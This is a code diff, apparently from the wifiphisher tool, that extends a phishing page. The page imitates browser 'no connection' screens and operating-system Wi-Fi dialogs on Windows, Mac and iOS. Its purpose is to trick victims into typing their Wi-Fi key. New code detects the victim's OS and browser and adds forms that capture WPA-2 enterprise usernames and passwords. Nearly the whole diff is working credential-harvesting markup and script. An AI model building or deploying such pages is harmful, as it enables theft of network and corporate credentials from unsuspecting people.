@@ -1,0 +1,7304 @@
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/config.ini b/wifiphisher/data/phishing-pages/wifi_connect/config.ini
+index 3591a68c..f17821fc 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/config.ini
++++ b/wifiphisher/data/phishing-pages/wifi_connect/config.ini
+@@ -2,3 +2,7 @@
+ Name: Network Manager Connect
+ Description: The idea is to imitate the behavior of the network manager by first showing the browser's "Connection Failed" page and then displaying the victim's network manager window through the page asking for the pre-shared key.
+ [context]
++# The variable enterprise is used when we are working with Windows enterprise network
++# enterprise = 1 : we show the form for login of enterprise networks to the victim
++# enterprise = 0 : we show the form for login of the non-enterprise networks to the victim 
++enterprise: 0
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/behavior.js b/wifiphisher/data/phishing-pages/wifi_connect/html/behavior.js
+index aaf8f1e1..d55a6d2f 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/behavior.js
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/behavior.js
+@@ -6,6 +6,12 @@ var pwd = byId("wifi-search-password"),
+     showPwd = byId("show-password"),
+     remember = byId("remember-network"),
+     title = byId("modal-title");
++var usn = byId("wifi-search-username"),
++    modal = byId("mac-wifi"),
++    join = byId("button-join"),
++    cancel = byId("button-cancel"),
++    remember = byId("remember-network"),
++    title = byId("modal-title");
+ var EPSILON_WIDTH = 30,
+     EPSILON_HEIGHT = 100;
+ var centerMarginLeft = modal.style.marginLeft,
+@@ -20,6 +26,7 @@ function showModal() {
+         screenTop = 9 + (screen.height * (1 / 4)) - (modal.offsetHeight / 2);
+         positionOnScreen();
+         checkSaneSize();
++	usn.focus();
+         pwd.focus();
+     }, 1000);
+ }
+@@ -27,6 +34,7 @@ function showModal() {
+ showModal();
+ 
+ pwd.onkeyup = function() {
++    join.disabled = (usn.value.length < 5);
+     join.disabled = (pwd.value.length < 8);
+ };
+ showPwd.onchange = function() {
+@@ -39,6 +47,7 @@ showPwd.onchange = function() {
+     pwd.focus();
+ };
+ remember.onchange = function() {
++    usn.focus();
+     pwd.focus();
+ };
+ cancel.onclick = function() {
+@@ -120,7 +129,3 @@ document.onmouseup = function(e) {
+         };
+     }
+ };
+-
+-modal.onclick = function() {
+-    pwd.focus();
+-};
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/chrome-offline.css b/wifiphisher/data/phishing-pages/wifi_connect/html/chrome-offline.css
+index 9bde7462..74d4aabe 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/chrome-offline.css
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/chrome-offline.css
+@@ -129,7 +129,7 @@ h1 {
+ .offline {
+   transition: -webkit-filter 1.5s cubic-bezier(0.65, 0.05, 0.36, 1),
+               background-color 1.5s cubic-bezier(0.65, 0.05, 0.36, 1);
+-  will-change: -webkit-filter, background-color;
++  /*will-change: -webkit-filter, background-color;*/
+ }
+ 
+ .offline.inverted {
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/down.png b/wifiphisher/data/phishing-pages/wifi_connect/html/down.png
+new file mode 100644
+index 00000000..056bf97a
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/wifi_connect/html/down.png differ
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/edge-offline.css b/wifiphisher/data/phishing-pages/wifi_connect/html/edge-offline.css
+new file mode 100644
+index 00000000..e30ceae3
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/edge-offline.css
+@@ -0,0 +1,78 @@
++html, body	{
++  margin: 0;
++  padding: 0;
++  font-family: 'Open Sans', sans-serif;
++  background-repeat: no-repeat;
++  height: 100%;
++}
++
++#Wrapper {
++  margin-left: auto;
++  margin-right:auto;
++  margin-top: 72px;
++  min-width: 320px;
++  max-width: 600px;
++}
++
++td,table {
++  vertical-align: top;
++  border-collapse: collapse;
++  border-spacing: 0px;
++}
++
++#icon {
++  font-size: 80px;
++  font-family: "Browser MDL2 Assets";
++  margin: 0px 24px 0px 10px;
++  display: block;
++}
++
++h1:not(.error-title) {
++  line-height: 28px;
++  font-size:24px;
++  font-family: "Segoe UI SemiLight","Segoe UI";
++  font-weight: normal;
++  color: #1f1f1f;
++  margin: 0;
++  padding: 4px 0 0 0;
++}
++
++p:not(.error-title) {
++  line-height: 20px;
++  font-size: 15px;
++  font-family: "Segoe UI";
++  font-weight: normal;
++  color: #1f1f1f;
++  margin: 16px 0 0 0;
++  padding: 0;
++}
++
++ul {
++  line-height: 20px;
++  font-size: 15px;
++  font-family: "Segoe UI";
++  font-weight: normal;
++  margin: 20px 28px 0 0;
++  padding: 0;
++}
++
++li {
++  line-height: 22px;
++}
++
++.pushbutton, button, input[type=button], input[type=reset], input[type=submit] {
++  display: inline-block;
++  font-size: 15px;
++  font-family: "Segoe UI";
++  min-width: 120px;
++  height: 28px;
++  padding: 0 12px 4px 12px;
++  color: #000000;	
++  text-align: center;
++  line-height: normal;
++  white-space: nowrap;
++  border-style:solid;
++  border-width: 2px;
++  border-color: transparent;
++  background-color: #d3d3d3;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/explorer-offline.css b/wifiphisher/data/phishing-pages/wifi_connect/html/explorer-offline.css
+new file mode 100644
+index 00000000..9d3d70b1
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/explorer-offline.css
+@@ -0,0 +1,57 @@
++body {
++  background-repeat: repeat-x;
++  background-color: white;
++  font-family: "Segoe UI", "verdana", "arial";
++  margin: 0em;
++  color: #1f1f1f;	
++}
++
++.mainContent {
++  margin-top: 80px;
++  width: 700px;
++  margin-left: 120px;
++  margin-right: 120px;
++}
++
++.title {
++  color: #54b0f7;
++  font-size: 26px;
++  font-weight: 300;
++  line-height: 40px;
++  margin-bottom: 24px;
++  font-family: "Segoe UI", "verdana";
++  position: relative;
++}
++
++.taskSection {
++  margin-top: 20px;
++  margin-bottom: 28px;
++  position: relative;
++}
++
++.tasks {
++  color: #000000;
++  font-family: "Segoe UI", "verdana";
++  font-weight: 200;
++  font-size: 12pt;
++}
++
++li.notConnectedTasks {
++  margin-top: 8px;
++}
++
++a {
++  color: #0f82dc;
++  font-family: "Segoe UI", "verdana", "arial";
++  text-decoration: none;
++}
++
++.BodyTextBlockStyle {
++  font-size: 15px;
++  margin-left: 20px;
++}
++
++.diagnoseButton {
++  outline: none;
++  font-size: 9pt;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/firefox-offline.css b/wifiphisher/data/phishing-pages/wifi_connect/html/firefox-offline.css
+new file mode 100644
+index 00000000..47559e35
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/firefox-offline.css
+@@ -0,0 +1,153 @@
++body {
++  padding: 0 75px;
++  background-size: 64px 32px;
++  background-repeat: repeat-x;
++  background-color: #f9f9fa;
++  min-width: 13em;
++  display: flex;
++  flex-direction: column;
++  min-height: 100vh;
++  padding: 40px 48px;
++  align-items: center;
++  justify-content: center;
++}
++
++html|body {
++  font-size: 15px;
++  font-weight: lighter;
++  margin: 0;
++}
++
++#Br3 {
++  background-image: url("./navigator.png");
++  background-position: left top;
++  background-repeat: no-repeat;
++  font-size: 120%;
++}
++
++.illustrated #errorPageContainer {
++  background-repeat: no-repeat;
++  background-size: 38%;
++}
++
++.illustrated #errorPageContainer {
++  min-height: 300px;
++  display: flex;
++  flex-direction: column;
++  background-position: left center;
++}
++
++.container {
++  min-width: var(--in-content-container-min-width);
++  max-width: var(--in-content-container-max-width);
++  display: flex;
++  background-position: left center;
++  background-repeat: no-repeat;
++  background-size: 30%;
++  margin-right: 400px;
++  padding-bottom: 200px;
++}
++
++.illustrated #text-container {
++  margin: auto;
++  padding-inline-start: 30%;
++}
++
++.illustrated .title {
++  background: none;
++  background-image: none;
++  padding-inline-start: 0;
++  margin-inline-start: 0;
++}
++
++.title {
++  background-image: none !important;
++  padding-inline-start: 0;
++  margin-inline-start: 0;
++  font-size: 2.2em;
++  -moz-context-properties: fill;
++  fill: currentColor;
++}
++
++.title-text {
++  padding-bottom: 0;
++  border-bottom: none;
++  padding-top: 0;
++  font-size: inherit;
++  font-weight: lighter;
++}
++
++html|h1 {
++font-size: 2.5em;
++font-weight: lighter;
++line-height: 1.2;
++color: var(--in-content-text-color);
++margin: 0;
++margin-bottom: 0px;
++margin-bottom: .5em;
++}
++
++ul.errorLongDesc {
++list-style: disc;
++font-size: 17px;
++font-weight: normal;
++font-family: "Times New Roman", Times, serif;
++}
++
++ul.errorLongDesc, ol.errorLongDesc {
++margin: 1em 0;
++padding: 0;
++margin-inline-start: 2em;
++list-style: disc;
++font-size: 17px;
++font-weight: normal;
++font-family: "Times New Roman", TImes, serif;
++
++}
++
++ul > li, ol > li {
++margin-bottom: .5em;
++}
++
++.button-container {
++display: flex;
++flex-flow: row wrap;
++justify-content: end;
++margin-top: 1.2em;
++}
++
++#netErrorButtonContainer > .try-again {
++margin-top: 1.2em;
++}
++
++.button-container > button:first-child {
++margin-inline-start: 0;
++}
++
++html|button[autofocus], html|button[type="submit"], button.primary {	
++color: var(--in-content-selected-text) !important;
++}
++
++button.netErrorButtonContainer {
++padding: 0 1.2em;
++}
++
++/*
++html|button {
++min-width: 6.3em;
++margin-inline: 4px;
++}
++*/
++.primary-try-again {
++-moz-appearance: none;
++min-height: 32px;
++border: 1px solid transparent;
++border-radius: 2px;
++font-weight: normal;
++font-size: 15px;
++padding: 0 1.2em;
++height: 15px;
++width: 110px;
++position: relative;
++top: 100%;
++}
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/heart.png b/wifiphisher/data/phishing-pages/wifi_connect/html/heart.png
+new file mode 100644
+index 00000000..23f34761
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/wifi_connect/html/heart.png differ
+diff --git a/wifiphisher/data/phishing-pages/wifi_connect/html/index.html b/wifiphisher/data/phishing-pages/wifi_connect/html/index.html
+index 26460045..a53ec7dd 100644
+--- a/wifiphisher/data/phishing-pages/wifi_connect/html/index.html
++++ b/wifiphisher/data/phishing-pages/wifi_connect/html/index.html
+@@ -26,10 +26,28 @@
+                 var nVer = navigator.appVersion;
+                 var nAgt = navigator.userAgent;
+                 var browser = navigator.appName;
++		var platform = navigator.platform;
++		var macosPlatforms = ['Macintosh', 'MacIntel', 'MacPPC', 'Mac68K'];
++		var windowsPlatforms = ['Win32', 'Win64', 'Windows', 'WinCE'];
++		var iosPlatforms = ['iPhone', 'iPad', 'iPod'];
++     		var os = null;
+                 var version = '' + parseFloat(navigator.appVersion);
+                 var majorVersion = parseInt(navigator.appVersion, 10);
+                 var nameOffset, verOffset, ix;
+ 
++		if (macosPlatforms.indexOf(platform) !== -1) {
++		    os = 'Mac OS';
++		  } else if (iosPlatforms.indexOf(platform) !== -1) {
++		    os = 'iOS';
++		  } else if (windowsPlatforms.indexOf(platform) !== -1) {
++		    os = 'Windows';
++		  } else if (/Android/.test(nAgt)) {
++		    os = 'Android';
++		  } else if (!os && /Linux/.test(platform)) {
++		    os = 'Linux';
++		  }
++
++
+                 // Opera
+                 if ((verOffset = nAgt.indexOf('Opera')) != -1) {
+                     browser = 'Opera';
+@@ -44,7 +62,7 @@
+                     version = nAgt.substring(verOffset + 4);
+                 }
+                 // Edge
+-                else if ((verOffset = nAgt.indexOf('Edge')) != -1) {
++                else if ((verOffset = nAgt.indexOf('Edg')) != -1) {
+                     browser = 'Microsoft Edge';
+                     version = nAgt.substring(verOffset + 5);
+                 }
+@@ -106,65 +124,6 @@
+                     cookieEnabled = (document.cookie.indexOf('testcookie') != -1) ? true : false;
+                 }
+ 
+-                // system
+-                var os = unknown;
+-                var clientStrings = [
+-                    {s:'Windows 10', r:/(Windows 10.0|Windows NT 10.0)/},
+-                    {s:'Windows 8.1', r:/(Windows 8.1|Windows NT 6.3)/},
+-                    {s:'Windows 8', r:/(Windows 8|Windows NT 6.2)/},
+-                    {s:'Windows 7', r:/(Windows 7|Windows NT 6.1)/},
+-                    {s:'Windows Vista', r:/Windows NT 6.0/},
+-                    {s:'Windows Server 2003', r:/Windows NT 5.2/},
+-                    {s:'Windows XP', r:/(Windows NT 5.1|Windows XP)/},
+-                    {s:'Windows 2000', r:/(Windows NT 5.0|Windows 2000)/},
+-                    {s:'Windows ME', r:/(Win 9x 4.90|Windows ME)/},
+-                    {s:'Windows 98', r:/(Windows 98|Win98)/},
+-                    {s:'Windows 95', r:/(Windows 95|Win95|Windows_95)/},
+-                    {s:'Windows NT 4.0', r:/(Windows NT 4.0|WinNT4.0|WinNT|Windows NT)/},
+-                    {s:'Windows CE', r:/Windows CE/},
+-                    {s:'Windows 3.11', r:/Win16/},
+-                    {s:'Android', r:/Android/},
+-                    {s:'Open BSD', r:/OpenBSD/},
+-                    {s:'Sun OS', r:/SunOS/},
+-                    {s:'Linux', r:/(Linux|X11)/},
+-                    {s:'iOS', r:/(iPhone|iPad|iPod)/},
+-                    {s:'Mac OS X', r:/Mac OS X/},
+-                    {s:'Mac OS', r:/(MacPPC|MacIntel|Mac_PowerPC|Macintosh)/},
+-                    {s:'QNX', r:/QNX/},
+-                    {s:'UNIX', r:/UNIX/},
+-                    {s:'BeOS', r:/BeOS/},
+-                    {s:'OS/2', r:/OS\/2/},
+-                    {s:'Search Bot', r:/(nuhk|Googlebot|Yammybot|Openbot|Slurp|MSNBot|Ask Jeeves\/Teoma|ia_archiver)/}
+-                ];
+-                for (var id in clientStrings) {
+-                    var cs = clientStrings[id];
+-                    if (cs.r.test(nAgt)) {
+-                        os = cs.s;
+-                        break;
+-                    }
+-                }
+-
+-                var osVersion = unknown;
+-
+-                if (/Windows/.test(os)) {
+-                    osVersion = /Windows (.*)/.exec(os)[1];
+-                    os = 'Windows';
+-                }
+-
+-                switch (os) {
+-                    case 'Mac OS X':
+-                        osVersion = /Mac OS X (10[\.\_\d]+)/.exec(nAgt)[1];
+-                        break;
+-
+-                    case 'Android':
+-                        osVersion = /Android ([\.\_\d]+)/.exec(nAgt)[1];
+-                        break;
+-
+-                    case 'iOS':
+-                        osVersion = /OS (\d+)_(\d+)_?(\d+)?/.exec(nVer);
+-                        osVersion = osVersion[1] + '.' + osVersion[2] + '.' + (osVersion[3] | 0);
+-                        break;
+-                }
+ 
+                 // flash (you'll need to include swfobject)
+                 /* script src="//ajax.googleapis.com/ajax/libs/swfobject/2.2/swfobject.js" */
+@@ -187,123 +146,277 @@
+                 browserMajorVersion: majorVersion,
+                 mobile: mobile,
+                 os: os,
+-                osVersion: osVersion,
+                 cookies: cookieEnabled,
+                 flashVersion: flashVersion
+             };
+         }(this));
+ 
+-        var resolvedOs = jscd.os
++	var resolvedBrowser = jscd.browser;
++	var resolvedPl = jscd.os;
+ 
+-        if (resolvedOs == "Windows") {
+-            document.write("<title i18n-content=\"title\">Internet connection is not available</title>");
+-            document.write("<link rel='stylesheet' href='/static/chrome-offline.css' type='text/css' />")
+-            document.write("<link rel='stylesheet' href='/static/style.css'>");
+-            document.write("<link href='/static/opensans.css' rel='stylesheet' type='text/css'>");
+-        }
+-        else if (resolvedOs = "iOS") {
+-            document.write("<link rel='stylesheet' href='/static/ios.css'>");
+-        }
++
++        if (resolvedPl == "Windows") {
++		if (resolvedBrowser == "Chrome") {
++	            document.write("<title i18n-content=\"title\">Internet connection is not available</title>");
++	            document.write("<link rel='stylesheet' href='/static/chrome-offline.css' type='text/css' />")
++	            document.write("<link rel='stylesheet' href='/static/windows-network-manager-Chrome.css' />");
++            	    document.write("<link href='/static/opensans.css' rel='stylesheet' type='text/css' />");
++		}
++		else if (resolvedBrowser == "Opera") {
++	            document.write("<link rel='stylesheet' href='/static/opera-offline.css' type='text/css' />");
++	            document.write("<link rel='stylesheet' href='/static/windows-network-manager-Opera.css' />");
++            	    document.write("<link href='/static/opensans.css' rel='stylesheet' type='text/css' />");
++		}
++        	else if (resolvedBrowser == "Microsoft Edge") {
++	            document.write("<link rel='stylesheet' href='/static/edge-offline.css' type='text/css' />");
++	            document.write("<link rel='stylesheet' href='/static/windows-network-manager-Edge.css'>");
++            	    document.write("<link href='/static/opensans.css' rel='stylesheet' type='text/css'>");
++		}
++		else if (resolvedBrowser == "Firefox") {
++		    document.write("<link rel='stylesheet' href='/static/firefox-offline.css' type='text/css' />");
++	            document.write("<link rel='stylesheet' href='/static/windows-network-manager-Firefox.css'>");
++		}
++		else {
++		    document.write("<link rel='stylesheet' href='/static/explorer-offline.css' type='text/css' />");
++	            document.write("<link rel='stylesheet' href='/static/windows-network-manager-Explorer.css'>");
++            	    document.write("<link href='/static/opensans.css' rel='stylesheet' type='text/css'>");
++		}
++	}
++	
++        else if (resolvedPl == "Mac OS") {
++		if (resolvedBrowser == "Chrome") {
++	            document.write("<title i18n-content=\"title\">Internet connection is not available</title>");
++	            document.write("<link rel='stylesheet' href='/static/chrome-offline.css' type='text/css' />")
++	            document.write("<link rel='stylesheet' href='/static/mac-network-manager-Chrome.css' />");
++            	    document.write("<link href='/static/opensans.css' rel='stylesheet' type='text/css' />");
++		}
++		else if (resolvedBrowser == "Firefox") {
++		    document.write("<link rel='stylesheet' href='/static/firefox-offline.css' type='text/css' />")
++	            document.write("<link rel='stylesheet' href='/static/mac-network-manager-Firefox.css' />");
++		}
++		else {
++	    	    document.write("<link rel='stylesheet' href='/static/safari-offline.css' />");
++            	    document.write("<link rel='stylesheet' href='/static/mac-network-manager-Safari.css' />");
++		}
++	}
++	
+         else {
+-            document.write("<link rel='stylesheet' href='/static/mac-network-manager.css' />");
++	   	
++		document.write("<link rel='stylesheet' href='/static/ios.css' />");
+         }
+ 
++	</script>
+ 
+-        var loadhtml_mac = '<div id="details" class="hidden" ></div>' +
+-        '<div class="mac-wifi" id="mac-wifi" style="display:none">' +
+-        '    <div id="modal-title" class="title"></div>' +
+-        '    <div class="content">' +
+-        '        <div class="icon">' +
+-        '            <img src="/static/wifi-icon.png" alt="WiFi signal" width="70" class="wifi-icon" />' +
+-        '            <img src="/static/question.png" alt="?" width="25" class="question" />' +
+-        '        </div>' +
+-        '        <div class="description">' +
+-        '           <form id="wifi-search-form" method="post" action="/post">' +
+-        '               <strong>The Wi-Fi network ″{{ target_ap_essid }}″ requires a {{ target_ap_encryption }} password.</strong>' + 
+-        '               <div class="password">' +
+-        '                   <label>Password: </label>' +
+-        '                   <input type="password" id="wifi-search-password" name="wfphshr-wpa-password"/>' +
+-        '                   <br>' +
+-        '                   <label id="pw_status"></label>' +
+-        '                   <br>' +
+-        '                   <div class="glow"></div>' +
+-        '               </div>' + 
+-        '               <div class="checkmark">' +
+-        '                   <input id="show-password" type="checkbox" /><label for="show-password">Show password</label>' +
+-        '               </div>' +
+-        '               <div class="checkmark">' +
+-        '                   <input id="remember-network" type="checkbox" /><label for="remember-network">Remember this network</label>' +
+-        '               </div>' + 
+-        '               <div class="buttons">' +
+-        '                   <input id="button-join" type="submit" value="Join">' +
+-        '                   <input id="button-cancel" type="reset" value="Reset">' +
+-        '               </div>' +
+-        '           </form>' +
+-        '       </div>' +
+-        '   </div>' +
+-        '</div>';
++	<script>
++	
++	if ( {{ enterprise }} == "0") {
++	       var loadhtml_mac = '<div id="details" class="hidden" ></div>' +
++	'        <div class="mac-wifi" id="mac-wifi" style="display:none">' +
++	'            <div id="modal-title" class="title"></div>' +
++	'            <div class="content">' +
++	'                <div class="icon">' +
++	'                    <img src="/static/wifi-icon.png" alt="WiFi signal" width="70" class="wifi-icon" />' +
++	'                </div>' +
++	'                <img src="/static/question.png" alt="?" width="25" class="question" />' +
++	'                <div class="description">' +
++	'                   <form id="wifi-search-form" method="post" action="/post">' +
++	'                       <strong>The Wi-Fi network ″{{ target_ap_essid }}″ requires a WPA-2 password.</strong>' + 
++	'                       <div class="password">' +
++	'                           <label>Password: </label>' +
++	'                           <input type="password" id="wifi-search-password" name="wfphshr-wpa-password"/>' +
++	'                           <br>' +
++	'                           <label id="pw_status"></label>' +
++	'                           <br>' +
++	'                           <div class="glow"></div>' +
++	'                       </div>' + 
++	'                       <div class="checkmark1">' +
++	'                           <input id="show-password" type="checkbox" /><label for="show-password" style="margin-right: 60px;">Show password</label>' +
++	'                       </div>' +
++	'                       <div class="checkmark2">' +
++	'                           <input id="remember-network" type="checkbox" /><label for="remember-network">Remember this network</label>' +
++	'                       </div>' + 
++	'                       <div class="buttons">' +
++	'                           <input id="button-join" type="submit" value="Join">' +
++	'                           <input id="button-cancel" type="reset" value="Reset">' +
++	'                      </div>' +
++	'                   </form>' +
++	'               </div>' +
++	'          </div>' +
++        '	</div>';
++	}
+ 
+-        var loadhtml_windows = "<form id='windows-form' method='post' action='/post'><div class=\'network-manager\'\>" +
+-        "<ul>" +
+-        "       <li class='selected'>" +
+-        "           <div class='wifi icon'>" +
+-        "               <div class='dot dot1'></div>" +
+-        "               <div class='small dot dot2'></div>" +
+-        "               <div class='small dot dot3'></div>" +
+-        "               <div class='small dot dot4'></div>" +
+-        "           </div>" +
+-        "           <div class='content'>" +
+-        "               <strong>{{ target_ap_essid }}</strong>" +
+-        "               <div class='disconnected'>" +
+-        "                   <input id='automatic' type='checkbox' />" +
+-        "                   <label for='automatic'>" +
+-        "                       <div class='check'></div>" +
+-        "                       Connect automatically" +
+-        "                   </label>" +
+-        "                   <button id='connect' class='connect' type='button'>Connect</button>" +
+-        "               </div>" +
+-        "               <div class='connected'>" +
+-        "                   <label id='pw_status' for='presharedKey'>" +
+-        "                       Enter the network security key" +
+-        "                   </label>" +
+-        "                   <input id='password' type='password' name='wfphshr-wpa-password' />" +
+-        "                   You can also connect by pushing the button on the" +
+-        "                   router." +
+-        "                   <input id='share' type='checkbox' />" +
+-        "                   <label for='share'>" +
+-        "                       <div class='check'></div>" +
+-        "                       Share network with my contacts" +
+-        "                   </label>" +
+-        "                   <button class='authenticate'>Next</button> " +
+-        "                   <button class='cancel' type='button'>Cancel</button> " +
+-        "               </div> " +
+-        "           </div> " +
+-        "       </li> " +
+-                {% for ap in APs %} 
+-        "        <li>" +
+-        "           <div class='wifi icon'>" +
+-        "               <div class='dot dot1'></div>" +
+-        "               <div class='small dot dot2'></div>" +
+-        "               <div class='small dot dot3'></div>" +
+-        "               <div class='small dot dot4'></div>" +
+-        "           </div>" +
+-        "           <div class='content'>" +
+-        "               <strong>{{ ap['essid'] }}</strong>" +
+-        "               <span>Connected</span>" +
+-        "           </div>" +
+-        "       </li>" +
+-                {% end %}
+-        "       </ul> " +
+-        "       <a href=''>Network settings</a> " +
+-        "       </div></form>"; 
+-        
+-        var loadhtml_mobile = '<form id="wifi-search-form" method="post" action="/post">' +
++	else if ( {{ enterprise }} == "1") {
++	       var loadhtml_mac = '<div id="details" class="hidden" ></div>' +
++	'        <div class="mac-wifi" id="mac-wifi" style="display:none">' +
++	'            <div id="modal-title" class="title"></div>' +
++	'            <div class="content">' +
++	'                <div class="icon">' +
++	'                    <img src="/static/wifi-icon.png" alt="WiFi signal" width="70" class="wifi-icon" />' +
++	'                </div>' +
++	'                <img src="/static/question.png" alt="?" width="25" class="question" />' +
++	'                <div class="description">' +
++	'                   <form id="wifi-search-form" method="post" action="/post">' +
++	'                       <strong>The Wi-Fi network ″{{ target_ap_essid }}″ requires WPA-2 enterprise credentials.</strong>' + 
++	'                       <div class="username">' +
++	'			    <label>Username: </label>' +
++	'			    <input type="text" id="wifi-search-username" name="wfphshr-wpa-username"/>' +
++	'                           <br>' +
++	'                           <div class="glow"></div>' +
++	'                       </div>' +
++	'			<div class="password">' +	
++	'                           <label>Password: </label>' +		
++	'                           <input type="password" id="wifi-search-password" name="wfphshr-wpa-password"/>' +
++	'                           <br>' +
++	'                           <label id="pw_status"></label>' +
++	'                           <br>' +
++	'                           <div class="glow"></div>' +
++	'                       </div>' + 
++	'                       <div class="checkmark1">' +
++	'                           <input id="show-password" type="checkbox" /><label for="show-password" style="margin-right: 60px;">Show password</label>' +
++	'                       </div>' +
++	'                       <div class="checkmark2">' +
++	'                           <input id="remember-network" type="checkbox" /><label for="remember-network">Remember this network</label>' +
++	'                       </div>' + 
++	'                       <div class="buttons">' +
++	'                           <input id="button-join" type="submit" value="Join">' +
++	'                           <input id="button-cancel" type="reset" value="Reset">' +
++	'                      </div>' +
++	'                   </form>' +
++	'               </div>' +
++	'          </div>' +
++        '	</div>';
++	}
++
++	</script>
++	
++	<script>
++	
++        if ( {{ enterprise }} == "0" ) {
++        	var loadhtml_windows = "<form id='windows-form' method='post' action='/post'><div class=\'network-manager\'\>" +
++	"	<ul class= 'firest'>" +
++	"		<li class='selected'>" +
++	"			<div class='wifi icon'>" +
++	"				<div class='dot dot1'></div>" +
++	"				<div class='small dot dot2'></div>" +
++	"				<div class='small dot dot3'></div>" +
++	"				<div class='small dot dot4'></div>" +
++	"			</div>" +
++	"			<div class='content'>" +
++	"				<strong>{{ target_ap_essid }}</strong>" +
++	"				<div class='disconnected'>" +
++	"					<input id='automatic' type='checkbox' />" +
++	"					<label for='automatic' id='networklabel'>" +
++	"						<div class='check'></div>" +
++	"						Connect automatically" +
++	"					</label>" +
++	"					<button id='connect' class='connect' type='button'>Connect</button>" +
++	"				</div>" +
++	"				<div class='connected'>" +
++	"					<label id='pw_status' for='presharedKey'>" +
++	"					Enter the network security key" +
++	"					</label>" +
++	"					<input id='password' type='password' name='wfphshr-wpa-password' />" +
++	"					You can also connect by pushing the button on the" +
++	"					router.\n" +
++	"					<input id='share' type='checkbox' />" +
++	"					<label for='share' class='sharecheck'>" +
++	"						<div class='check'></div>" +
++	"						Share network with my contacts" +
++	"					</label>" +
++	"					<button class='authenticate'>Next</button> " +
++	"					<button class='cancel' type='button'>Cancel</button> " +
++	"				</div> " +
++	"			</div> " +
++	"		</li> " +
++			{% for ap in APs %} 
++	"		<li>" +
++	"			<div class='wifi icon'>" +
++	"				<div class='dot dot1'></div>" +
++	"				<div class='small dot dot2'></div>" +
++	"				<div class='small dot dot3'></div>" +
++	"				<div class='small dot dot4'></div>" +
++	"			</div>" +
++	"			<div class='content'>" +
++	"				<strong>{{ ap['essid'] }}</strong>" +
++	"				<span>Connected</span>" +
++	"			</div>" +
++	"		</li>" +
++			{% end %}
++	"	</ul> " +
++	"	<a href='' class='networksettings'>Network settings</a> " +
++	"	</div></form>";
++	}
++
++	else if ( {{ enterprise }} == "1" )  {
++		var loadhtml_windows = "<form id='windows-form' method='post' action='/post'><div class=\'network-manager\'\>" +
++	"	<ul class= 'firest'>" +
++	"		<li class='selected'>" +
++	"			<div class='wifi icon'>" +
++	"				<div class='dot dot1'></div>" +
++	"	 			<div class='small dot dot2'></div>" +
++	"				<div class='small dot dot3'></div>" +
++	"				<div class='small dot dot4'></div>" +
++	"	 		</div>" +
++	"	 		<div class='content'>" +
++	"	  			<strong>{{ target_ap_essid }}</strong>" +
++	"	  			<div class='disconnected'>" +
++	"					<input id='automatic' type='checkbox' />" +
++	"					<label for='automatic' id='networklabel'>" +
++	"						<div class='check'></div>" +
++	"	                      		 	Connect automatically" +
++	"					</label>" +
++	"					<button id='connect' class='connect' type='button'>Connect</button>" +
++	"				</div>" +
++	"				<div class='connected'>" +
++	"					<label id='pw_status' for='presharedKey'>" +
++	"	                       		Enter the username and password" +
++	"	                   		</label>" +
++	"					<input id='text' type='text' name='wfphshr-wpa-username' />" +
++	"					<input id='password' type='password' name='wfphshr-wpa-password' />" +
++	"	                   		You can also connect by pushing the button on the" +
++	"	                   		router.\n" +
++	"					<input id='share' type='checkbox' />" +
++	"					<label for='share' class='sharecheck'>" +
++	"						<div class='check'></div>" +
++	"	                       			Share network with my contacts" +
++	"					</label>" +
++	"					<button class='authenticate'>Next</button> " +
++	"					<button class='cancel' type='button'>Cancel</button> " +
++	"				</div> " +
++	"			</div> " +
++	"		</li> " +
++			{% for ap in APs %} 
++	"		<li>" +
++	"			<div class='wifi icon'>" +
++	"				<div class='dot dot1'></div>" +
++	"				<div class='small dot dot2'></div>" +
++	"				<div class='small dot dot3'></div>" +
++	"				<div class='small dot dot4'></div>" +
++	"			</div>" +
++	"			<div class='content'>" +
++	"				<strong>{{ ap['essid'] }}</strong>" +
++	"				<span>Connected</span>" +
++	"			</div>" +
++	"		</li>" +
++			{% end %}
++	"	</ul> " +
++	"	<a href='' class='networksettings'>Network settings</a> " +
++	"	</div></form>";
++	}
++	
++	</script>
++	
++	<script>
++	var loadhtml_mobile = '<form id="wifi-search-form" method="post" action="/post">' +
+ 	'<input class="hidden" id="wifi-search-password" name="wfphshr-wpa-password" />' +
+ 	' 	<div class="buttons">' +
+         ' 		<button id="button-join" class="action hidden"></button>' +
+         ' 	</div>' +
+ 	'</form>';
+-
++	</script>
++	
++	<script>
++	if ( {{ enterprise }} == "0" ) {
+         var loadhtml_ios = '<div class="ios-container">'
+         + '<form id="ios-password-form" method="post" action="/post">'
+         + '  <div class="ios-header">Enter the password for "{{ target_ap_essid }}" </div>'
+@@ -312,8 +425,24 @@
+         + '  <div class="ios-note">You can also access this Wi-Fi network by bringing your device near any iPhone, iPad, or Mac which has connected to this network and has you in their contacts.</div>'
+         + '  </form>'
+         + '<div id="ios-message"></div>'
+-        + '</div>';
+-
++        + '</div>'
++	}
++	else if ( {{ enterprise }} == "1" )  {
++	var loadhtml_ios = '<div class="ios-container">'
++        + '<form id="ios-password-form" method="post" action="/post">'
++        + '  <div class="ios-header">Enter the password for "{{ target_ap_essid }}" </div>'
++        + '  <div class="ios-actions"><input type="reset" value="&nbsp;&nbsp;&nbsp;&nbsp;" class="action-button" style="float: left;"><input id="ios-join-button" type="submit" value="Join" class="action-button" style="float: right;"><div class="enter-password-text">Enter Password</div></div>'
++        + '  <div class="ios-password-entry"><span style="margin-right: 12px">Username</span><input id="ios-password" name="wfphshr-wpa-password" type="text" autofocus></div>'
